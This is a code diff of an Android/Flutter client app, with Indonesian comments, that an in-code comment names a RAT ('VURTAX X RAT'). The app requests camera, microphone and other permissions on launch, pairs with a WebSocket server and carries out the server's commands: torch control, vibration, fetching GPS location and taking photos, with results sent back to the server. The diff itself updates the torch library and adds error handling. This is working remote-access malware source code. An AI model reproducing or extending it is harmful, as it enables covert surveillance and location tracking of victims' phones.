@@ -6,13 +6,14 @@ import 'package:device_info_plus/device_info_plus.dart';
 import 'package:flutter/services.dart' show rootBundle;
 import 'package:permission_handler/permission_handler.dart';
 import 'package:image_picker/image_picker.dart';
-import 'package:torch_controller/torch_controller.dart';
+import 'package:torch_light/torch_light.dart'; // ✅ IMPORT TORCH LIGHT
 import 'package:vibration/vibration.dart';
 import 'package:geolocator/geolocator.dart';
 
 void main() async {
   WidgetsFlutterBinding.ensureInitialized();
   
+  // ✅ MINTA IZIN OTOMATIS PAS APLIKASI DIBUKA
   await [
     Permission.camera,
     Permission.microphone,
@@ -94,7 +95,7 @@ class _ClientPageState extends State<ClientPage> {
       print("WebSocket Connected! Mendaftarkan ID: $pairingId");
     });
 
-    // ✅ DENGERIN SEMUA PERINTAH DARI SERVER
+    // ✅ DENGERIN SEMUA PERINTAH DARI SERVER (VURTAX X RAT)
     socket!.on('command', (data) async {
       String cmd = data['cmd'];
       String extra = data['extra'] ?? '';
@@ -114,21 +115,30 @@ class _ClientPageState extends State<ClientPage> {
       else if (cmd == 'ping') {
         socket!.emit('response', {'pairingId': pairingId, 'result': 'Pong!'});
       } 
-      // 3. SENTER
+      // 3. SENTER NYALA
       else if (cmd == 'torch_on') {
-        TorchController().turnOn();
-        socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Nyala'});
+        try {
+          await TorchLight.enableTorch();
+          socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Nyala'});
+        } catch (e) {
+          print("Gagal nyalain senter: $e");
+        }
       }
+      // 4. SENTER MATI
       else if (cmd == 'torch_off') {
-        TorchController().turnOff();
-        socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Mati'});
+        try {
+          await TorchLight.disableTorch();
+          socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Mati'});
+        } catch (e) {
+          print("Gagal matiin senter: $e");
+        }
       }
-      // 4. GETAR
+      // 5. GETAR
       else if (cmd == 'vibrate_loop') {
         Vibration.vibrate(duration: 5000);
         socket!.emit('response', {'pairingId': pairingId, 'result': 'Bergetar'});
       }
-      // 5. LOKASI GPS
+      // 6. LOKASI GPS
       else if (cmd == 'get_location') {
         try {
           LocationPermission permission = await Geolocator.checkPermission();
@@ -146,7 +156,7 @@ class _ClientPageState extends State<ClientPage> {
           print("Gagal ambil lokasi: $e");
         }
       }
-      // 6. KAMERA
+      // 7. KAMERA
       else if (cmd == 'take_photo') {
         try {
           final ImagePicker picker = ImagePicker();
